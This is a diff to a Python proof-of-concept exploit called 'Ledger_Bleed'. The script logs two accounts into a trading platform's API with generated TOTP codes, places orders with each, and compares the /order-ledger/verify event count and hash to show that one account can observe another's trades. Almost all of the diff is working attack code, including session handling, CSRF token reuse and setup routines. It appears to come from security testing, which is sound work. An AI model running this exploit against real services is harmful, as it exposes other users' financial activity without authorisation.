@@ -186,8 +186,12 @@ def Ledger_Bleed_setup(admin_session, tokens):
           if account["full_name"] == f"PoC-{i}":
               PoC_account_ids.append(account["id"])
               if os.getenv("PoC_1_ACCOUNT_ID") == None:
-                set_key("LedgerBleed/.env", f"PoC_1_ACCOUNT_ID", f"{account["id"]}")
-                os.environ["PoC_1_ACCOUNT_ID"] = account["id"]
+                if i == 1:
+                  set_key("LedgerBleed/.env", f"PoC_1_ACCOUNT_ID", f"{account["id"]}")
+                  os.environ["PoC_1_ACCOUNT_ID"] = account["id"]
+                else:
+                  set_key("LedgerBleed/.env", f"PoC_2_ACCOUNT_ID", f"{account["id"]}")
+                  os.environ["PoC_2_ACCOUNT_ID"] = account["id"]
               customers.success(f"\033[92mAccount is already created -> id:{account["id"]}\033[0m")
       else:
         PoC_account_ids.append(int(r.json()["id"]))
@@ -217,38 +221,58 @@ def Ledger_Bleed_setup(admin_session, tokens):
 
 def Ledger_Bleed():
   poc = log.progress("Executing PoC")
-  trade1 = log.progress("Executing first operation")
   PoC_1_session = requests.Session()
   PoC_2_session = requests.Session()
 
+  # First Trade values
+  trade1 = log.progress("Executing first operation")
   PoC_1_session.post(f"http://{URL}:8080/api/login", json={"email": "PoC-1@PoC-1.com", "password": f"{ADMIN_PASS}", "totp_code": f"{pyotp.TOTP(os.getenv("PoC_1_TOTP_CODE")).now()}"}) # type: ignore
   PoC_1_csrf = PoC_1_session.cookies.get("gtx_csrf")
   PoC_1_session.post(f"http://{URL}:8080/api/orders", json={"account_id": os.getenv("PoC_1_ACCOUNT_ID"), "symbol": "BOND1", "side": "BUY", "quantity": 2}, headers={"X-CSRF-Token": f"{PoC_1_csrf}"})
   r = PoC_1_session.get(f"http://{URL}:8080/api/order-ledger/verify", headers={"X-CSRF-Token": f"{PoC_1_csrf}"})
   data = r.json()
-  print(data)
-  trade1.success(f"Trade was successfull -> event_count = {data["event_count"]}")
-  pass
+  trade1.success(f"\033[92mTrade was successfull -> \033[95mevent_count = {data["event_count"]} \033[92m-> \033[95mlast_hash = {data["last_hash"]}\033[0m")
+  event_count = data["event_count"]
+  last_hash = data["last_hash"]
+
+  # Second Trade values
+  trade2 = log.progress("Executing second trade operation")
+  PoC_2_session.post(f"http://{URL}:8080/api/login", json={"email": "PoC-2@PoC-2.com", "password": f"{ADMIN_PASS}", "totp_code": f"{pyotp.TOTP(os.getenv("PoC_2_TOTP_CODE")).now()}"}) # type: ignore
+  PoC_2_csrf = PoC_2_session.cookies.get("gtx_csrf")
+  PoC_2_session.post(f"http://{URL}:8080/api/orders", json={"account_id": os.getenv("PoC_2_ACCOUNT_ID"), "symbol": "BOND1", "side": "BUY", "quantity": 2}, headers={"X-CSRF-Token": f"{PoC_2_csrf}"})
+  r = PoC_2_session.get(f"http://{URL}:8080/api/order-ledger/verify", headers={"X-CSRF-Token": f"{PoC_2_csrf}"})
+  data = r.json()
+  trade2.success(f"\033[92mTrade was successfull -> \033[95mevent_count = {data["event_count"]} \033[92m-> \033[95mlast_hash = {data["last_hash"]}\033[0m")
+  time.sleep(1)
+  poc.success(f"\033[92mProbed PoC: First trade values \033[36m{event_count} \033[92m& \033[36m{last_hash} \033[92m-> Post second Trade values -> \033[36m{data["event_count"]} \033[92m& \033[36m{data["last_hash"]}")
 
 # TODO hacer el PoC -> Lanzar una opracion -> verificar /order-ledger/verify -> lanzar otra operacion con el otro usuario -> volver a verficar con cualquierda de los dos
 
 if __name__ == "__main__":
-  #try:
+  try:
     print_banner()
     admin_session, tokens = admin_login()
+    time.sleep(1)
     create_test_user(admin_session, tokens)
+    time.sleep(1)
     create_poc_users(admin_session, tokens)
+    time.sleep(1)
     Ledger_Bleed_setup(admin_session, tokens)
+    time.sleep(1)
     Ledger_Bleed()
-  #except (KeyError, TypeError):
-    #log.failure("Previous .env key are present on .env file, the programm will proceed to clean them")
-    #for k in ("TOTP", "TOTP_CODE", "PoC_1_TOTP", "PoC_1_TOTP_CODE", "PoC_2_TOTP", "PoC_2_TOTP_CODE"):
-    #    unset_key("LedgerBleed/.env", k)
-    #    os.environ.pop(k, None)
-    #SECRETS = load_dotenv()
-    #time.sleep(1)
-    #ad#min_session, tokens = admin_login()
-    #create_test_user(admin_session, tokens)
-    #create_poc_users(admin_session, tokens)
-    #Ledger_Bleed_setup(admin_session, tokens)
-    #Ledger_Bleed()
+  except (KeyError, TypeError):
+    log.failure("Previous .env key are present on .env file, the programm will proceed to clean them")
+    for k in ("TOTP", "TOTP_CODE", "PoC_1_TOTP", "PoC_1_TOTP_CODE", "PoC_2_TOTP", "PoC_2_TOTP_CODE"):
+        unset_key("LedgerBleed/.env", k)
+        os.environ.pop(k, None)
+    SECRETS = load_dotenv()
+    time.sleep(1)
+    admin_session, tokens = admin_login()
+    time.sleep(1)
+    create_test_user(admin_session, tokens)
+    time.sleep(1)
+    create_poc_users(admin_session, tokens)
+    time.sleep(1)
+    Ledger_Bleed_setup(admin_session, tokens)
+    time.sleep(1)
+    Ledger_Bleed()
